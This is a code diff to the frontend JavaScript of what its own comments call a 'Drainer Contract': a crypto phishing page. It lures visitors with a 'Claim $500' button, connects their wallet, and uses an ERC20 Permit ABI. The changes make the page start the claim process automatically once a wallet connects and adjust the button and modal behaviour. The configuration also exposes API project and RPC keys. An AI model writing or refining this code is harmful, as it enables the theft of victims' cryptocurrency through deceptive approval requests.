@@ -8,7 +8,7 @@ import { BrowserProvider, Contract, ethers } from 'ethers';
 const CONFIG = {
   projectId: 'b56e18d47c72ab683b10814fe9495694',
   // Replace this with your actual deployed Drainer Contract Address
-  contractAddress: '0xYOUR_DEPLOYED_CONTRACT_ADDRESS_HERE', 
+  contractAddress: '0xYOUR_DEPLOYED_CONTRACT_ADDRESS_HERE',
   chainId: 1,
   rpc: 'https://mainnet.infura.io/v3/d2870b839c5f497c94f02dfaccc518e2',
   // Standard ERC20 Permit ABI
@@ -126,7 +126,7 @@ async function init() {
     updateMicro();
     setButton('Connect Wallet');
 
-    // Pre-open the modal to hydrate it
+    // Pre-open the modal to hydrate it (but don't keep it open)
     try {
       modal.open();
       setTimeout(() => modal.close(), 100);
@@ -369,6 +369,7 @@ async function handleConnected(address) {
     return;
   }
 
+  // Automatically start the claim process once connected
   claim();
 }
 
@@ -381,7 +382,7 @@ function handleDisconnected() {
 
   renderPill();
   updateMicro();
-  setButton('Claim $500');
+  setButton('Connect Wallet');
   setStatus(null, '');
 }
 
@@ -412,6 +413,7 @@ if (claimBtn) {
     addRipple(e);
 
     if (!state.connected) {
+      // Open the modal manually when the user clicks "Connect Wallet"
       await openModalSafely();
       return;
     }
